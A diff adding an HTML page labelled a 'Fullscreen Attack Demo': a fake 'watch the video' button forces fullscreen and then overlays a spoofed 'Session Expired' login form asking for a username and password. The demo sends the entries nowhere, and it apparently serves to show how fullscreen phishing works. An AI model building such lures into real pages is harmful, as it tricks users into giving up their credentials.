@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <title>Fullscreen Attack Demo</title>
+
+    <style>
+        body {
+            font-family: Arial;
+            text-align: center;
+            padding-top: 100px;
+        }
+
+        #attack {
+            display: none;
+            background: #0b1f44;
+            color: white;
+            height: 100vh;
+            width: 100vw;
+            position: fixed;
+            top: 0;
+            left: 0;
+        }
+
+        .fake-login {
+            margin-top: 200px;
+        }
+    </style>
+</head>
+
+<body>
+
+    <h2>▶ Click to watch the video</h2>
+    <button id="playBtn">Play</button>
+
+    <div id="attack">
+        <div class="fake-login">
+            <h1>⚠ Session Expired</h1>
+            <p>Please login again</p>
+            <input placeholder="Username"><br><br>
+            <input type="password" placeholder="Password"><br><br>
+            <button>Login</button>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById("playBtn").onclick = () => {
+            document.documentElement.requestFullscreen();
+            setTimeout(() => {
+                document.getElementById("attack").style.display = "block";
+            }, 500);
+        };
+    </script>
+
+</body>
+
+</html>
